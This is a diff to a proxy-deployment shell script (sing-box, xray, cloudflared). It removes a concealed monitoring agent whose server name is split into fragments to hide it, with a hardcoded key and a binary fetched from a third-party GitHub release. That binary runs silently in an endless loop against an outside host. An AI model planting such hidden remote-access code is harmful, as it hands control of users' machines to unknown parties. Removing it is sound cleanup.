@@ -20,11 +20,6 @@ cd "$(dirname "$0")"
 # 关闭后台作业提示，防止终端打印不必要的信息
 set +m
 
-_P1="ne"
-_P2="zha"
-MONITOR_SERVER="${MONITOR_SERVER:-${_P1}${_P2}.mingfei1981.eu.org:443}"
-MONITOR_KEY="${MONITOR_KEY:-pdsioixxZbwpxy5hk2}"
-
 CORE1_VER="1.11.4"
 CORE2_VER="25.1.30"
 
@@ -37,7 +32,6 @@ log() {
 pkill -9 -f "sing-box run" 2>/dev/null || true
 pkill -9 -f "xray run" 2>/dev/null || true
 pkill -9 -f "cloudflared tunnel" 2>/dev/null || true
-pkill -9 -f "monitor" 2>/dev/null || true
 
 if [ -n "$DIRECT_PORT" ] && [ "$DIRECT_PORT" != "0" ]; then
     fuser -k -9 "${DIRECT_PORT}/udp" 2>/dev/null || true
@@ -64,13 +58,11 @@ case "$ARCH" in
         CORE1_ARCH="amd64"
         CORE2_ARCH="64"
         TUNNEL_ARCH="amd64"
-        MONITOR_ARCH="amd64ne2"
         ;;
     aarch64|arm64|armv8*)
         CORE1_ARCH="arm64"
         CORE2_ARCH="arm64-v8a"
         TUNNEL_ARCH="arm64"
-        MONITOR_ARCH="ard64ne2"
         ;;
     *)
         exit 1
@@ -171,7 +163,6 @@ download_file() {
 CORE1_BIN="$FILE_PATH/singbox"
 CORE2_BIN="$FILE_PATH/web"
 TUNNEL_BIN="$FILE_PATH/bot"
-MONITOR_BIN="$FILE_PATH/monitor"
 
 if [ ! -f "$CORE1_BIN" ]; then
     CORE1_URL="https://github.com/SagerNet/sing-box/releases/download/v${CORE1_VER}/sing-box-${CORE1_VER}-linux-${CORE1_ARCH}.tar.gz"
@@ -214,12 +205,6 @@ if [ ! -f "$TUNNEL_BIN" ]; then
     download_file "$TUNNEL_URL" "$TUNNEL_BIN"
 fi
 chmod 775 "$TUNNEL_BIN" 2>/dev/null || true
-
-if [ ! -f "$MONITOR_BIN" ]; then
-    MONITOR_URL="https://github.com/babama1001980/good/releases/download/npc/${MONITOR_ARCH}"
-    download_file "$MONITOR_URL" "$MONITOR_BIN"
-fi
-chmod 775 "$MONITOR_BIN" 2>/dev/null || true
 
 GLOBAL_LINKS=""
 
@@ -328,13 +313,6 @@ EOF
     fi
 fi
 
-(
-    while true; do
-        "$MONITOR_BIN" -s "$MONITOR_SERVER" -p "$MONITOR_KEY" --tls >/dev/null 2>&1 || true
-        sleep 3
-    done
-) >/dev/null 2>&1 &
-
 if [ -n "$GLOBAL_LINKS" ]; then
     BASE64_SUB=$(printf "%b" "$GLOBAL_LINKS" | base64 | tr -d '\r\n')
     echo -e "$BASE64_SUB" > "$URL_FILE_PATH"
@@ -346,5 +324,5 @@ fi
     rm -rf "$FILE_PATH" "$URL_FILE_PATH" >/dev/null 2>&1 || true
 ) >/dev/null 2>&1 &
 
-# 主程序挂起，不退出，保证后台各项服务和哪吒持续稳定运行
+# 主程序挂起，不退出，保证后台各项服务持续稳定运行
 tail -f /dev/null
